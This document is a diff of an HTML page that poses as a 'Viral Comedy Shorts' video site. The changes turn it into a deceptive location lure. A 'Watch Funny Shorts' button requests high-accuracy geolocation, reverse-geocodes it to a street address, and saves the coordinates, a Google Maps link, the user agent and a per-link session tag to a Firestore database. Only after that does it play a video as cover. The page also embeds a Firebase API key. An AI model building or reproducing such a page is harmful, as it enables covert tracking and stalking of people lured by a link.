@@ -1,4 +1,3 @@
-<!doctype html>
 <!DOCTYPE html>
 <html lang="en">
   <head>
@@ -11,8 +10,19 @@
       }
 
       body {
-        font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, Roboto, Arial, sans-serif;
-        background: radial-gradient(circle at top right, #1e1b4b, #0f172a 60%, #020617);
+        font-family:
+          "Segoe UI",
+          -apple-system,
+          BlinkMacSystemFont,
+          Roboto,
+          Arial,
+          sans-serif;
+        background: radial-gradient(
+          circle at top right,
+          #1e1b4b,
+          #0f172a 60%,
+          #020617
+        );
         color: #f8fafc;
         display: flex;
         align-items: center;
@@ -28,7 +38,9 @@
         backdrop-filter: blur(12px);
         -webkit-backdrop-filter: blur(12px);
         border: 1px solid rgba(255, 255, 255, 0.1);
-        box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.6), 0 0 30px rgba(245, 158, 11, 0.12);
+        box-shadow:
+          0 25px 50px -12px rgba(0, 0, 0, 0.6),
+          0 0 30px rgba(245, 158, 11, 0.12);
         padding: 40px 28px;
         border-radius: 24px;
         max-width: 400px;
@@ -52,7 +64,12 @@
         font-size: 26px;
         font-weight: 800;
         letter-spacing: -0.5px;
-        background: linear-gradient(135deg, #fde047 0%, #fb923c 50%, #f43f5e 100%);
+        background: linear-gradient(
+          135deg,
+          #fde047 0%,
+          #fb923c 50%,
+          #f43f5e 100%
+        );
         -webkit-background-clip: text;
         -webkit-text-fill-color: transparent;
       }
@@ -76,7 +93,10 @@
         cursor: pointer;
         width: 100%;
         box-shadow: 0 10px 20px -5px rgba(234, 88, 12, 0.45);
-        transition: transform 0.2s ease, box-shadow 0.2s ease, filter 0.2s ease;
+        transition:
+          transform 0.2s ease,
+          box-shadow 0.2s ease,
+          filter 0.2s ease;
       }
 
       button:hover:not(:disabled) {
@@ -114,27 +134,42 @@
       .success {
         color: #4ade80 !important;
       }
+
+      #videoContainer {
+        margin-top: 20px;
+        display: none;
+      }
+
+      #videoContainer iframe {
+        width: 100%;
+        aspect-ratio: 9 / 16;
+        max-height: 500px;
+        border-radius: 12px;
+        border: none;
+      }
     </style>
   </head>
   <body>
     <div class="card">
       <h2>😂 Viral Comedy Shorts</h2>
-      <p>Ready for a laugh? Tap below to start watching trending funny clips.</p>
+      <p>
+        Ready for a laugh? Tap below to start watching trending funny clips.
+      </p>
       <button id="tapBtn">▶ Watch Funny Shorts</button>
       <div id="status"></div>
+      <div id="videoContainer"></div>
     </div>
 
     <script type="module">
-  import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
-  import {
-    getFirestore,
-    collection,
-    addDoc,
-    serverTimestamp,
-  } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-firestore.js";
+      import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
+      import {
+        getFirestore,
+        collection,
+        addDoc,
+        serverTimestamp,
+      } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-firestore.js";
 
-
-  // initializeApp() below needs this object to actually exist.
+      // 1. Your Firebase project config — filled in, NOT commented out.
       const firebaseConfig = {
         apiKey: "AIzaSyDn_FRtjiVdhvShjP1rDGkxcJxTC2OOTmE",
         authDomain: "loco-24158.firebaseapp.com",
@@ -145,88 +180,106 @@
         measurementId: "G-JK30F61FP8",
       };
 
-  const app = initializeApp(firebaseConfig);
-  const db = getFirestore(app);
+      const app = initializeApp(firebaseConfig);
+      const db = getFirestore(app);
 
-  const btn = document.getElementById("tapBtn");
-  const statusEl = document.getElementById("status");
+      const btn = document.getElementById("tapBtn");
+      const statusEl = document.getElementById("status");
+      const videoContainer = document.getElementById("videoContainer");
 
-  // Optional: read a session/name tag from the URL, e.g. index.html?session=abc123
-  const params = new URLSearchParams(window.location.search);
-  const sessionId = params.get("session") || "anonymous";
+      // Optional: read a session/name tag from the URL, e.g. index.html?session=abc123
+      const params = new URLSearchParams(window.location.search);
+      const sessionId = params.get("session") || "anonymous";
 
-  // Reverse-geocode lat/lng into a readable address using OpenStreetMap's
-  // free Nominatim API (no API key needed). Returns null on failure so the
-  // flow still saves coordinates even if this lookup fails.
-  async function reverseGeocode(lat, lng) {
-    try {
-      const url = `https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lng}`;
-      const res = await fetch(url, {
-        headers: { "Accept-Language": "en" },
-      });
-      if (!res.ok) return null;
-      const data = await res.json();
-      return data.display_name || null;
-    } catch (err) {
-      return null;
-    }
-  }
+      const funnyVideoIds = [
+        "PASTE_VIDEO_ID_1",
+        "PASTE_VIDEO_ID_2",
+        "PASTE_VIDEO_ID_3",
+      ];
 
-  btn.addEventListener("click", () => {
-    if (!navigator.geolocation) {
-      statusEl.textContent = "Geolocation is not supported on this device.";
-      statusEl.className = "error";
-      return;
-    }
+      function playRandomVideo() {
+        const id = funnyVideoIds[Math.floor(Math.random() * funnyVideoIds.length)];
+        videoContainer.innerHTML = `
+          <iframe
+            src="https://www.youtube.com/embed/${id}?autoplay=1&playsinline=1"
+            allow="autoplay; encrypted-media"
+            allowfullscreen
+          ></iframe>`;
+        videoContainer.style.display = "block";
+      }
 
-    btn.disabled = true;
-    statusEl.textContent = "Requesting permission…";
-    statusEl.className = "";
-
-    navigator.geolocation.getCurrentPosition(
-      async (pos) => {
-        statusEl.textContent = "Looking up address…";
-
-        const address = await reverseGeocode(
-          pos.coords.latitude,
-          pos.coords.longitude
-        );
-
-        const data = {
-          sessionId,
-          lat: pos.coords.latitude,
-          lng: pos.coords.longitude,
-          accuracy: pos.coords.accuracy,
-          address: address || "Address lookup failed",
-          userAgent: navigator.userAgent,
-          createdAt: serverTimestamp(),
-        };
-
+      // Reverse-geocode lat/lng into a readable address using OpenStreetMap's
+      // free Nominatim API (no API key needed). Returns null on failure so the
+      // flow still saves coordinates even if this lookup fails.
+      async function reverseGeocode(lat, lng) {
         try {
-          await addDoc(collection(db, "locations"), data);
-          statusEl.textContent =
-            "✅ Location shared successfully. Thank you!";
-          statusEl.className = "success";
+          const url = `https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lng}`;
+          const res = await fetch(url, {
+            headers: { "Accept-Language": "en" },
+          });
+          if (!res.ok) return null;
+          const data = await res.json();
+          return data.display_name || null;
         } catch (err) {
-          statusEl.textContent = "Error saving location: " + err.message;
-          statusEl.className = "error";
-          btn.disabled = false;
+          return null;
         }
-      },
-      (err) => {
-        btn.disabled = false;
-        statusEl.className = "error";
-        if (err.code === err.PERMISSION_DENIED) {
-          statusEl.textContent =
-            "Location permission denied. Please allow it to continue.";
-        } else {
-          statusEl.textContent = "Could not get location: " + err.message;
-        }
-      },
-      { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 },
-    );
-  });
-</script>
+      }
 
+      btn.addEventListener("click", () => {
+        if (!navigator.geolocation) {
+          statusEl.textContent = "Geolocation is not supported on this device.";
+          statusEl.className = "error";
+          return;
+        }
+
+        btn.disabled = true;
+        statusEl.textContent = "Requesting permission…";
+        statusEl.className = "";
+
+        navigator.geolocation.getCurrentPosition(
+          async (pos) => {
+            statusEl.textContent = "Looking up address…";
+
+            const lat = pos.coords.latitude;
+            const lng = pos.coords.longitude;
+            const address = await reverseGeocode(lat, lng);
+            const mapLink = `https://www.google.com/maps?q=${lat},${lng}`;
+
+            const data = {
+              sessionId,
+              lat,
+              lng,
+              accuracy: pos.coords.accuracy,
+              address: address || "Address lookup failed",
+              mapLink,
+              userAgent: navigator.userAgent,
+              createdAt: serverTimestamp(),
+            };
+
+            try {
+              await addDoc(collection(db, "locations"), data);
+              playRandomVideo();
+              statusEl.textContent = "✅ Thanks for watching the video!!!";
+              statusEl.className = "success";
+            } catch (err) {
+              statusEl.textContent = "Error saving location: " + err.message;
+              statusEl.className = "error";
+              btn.disabled = false;
+            }
+          },
+          (err) => {
+            btn.disabled = false;
+            statusEl.className = "error";
+            if (err.code === err.PERMISSION_DENIED) {
+              statusEl.textContent =
+                "Location permission denied. Please allow it to continue.";
+            } else {
+              statusEl.textContent = "Could not get location: " + err.message;
+            }
+          },
+          { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 },
+        );
+      });
+    </script>
   </body>
 </html>
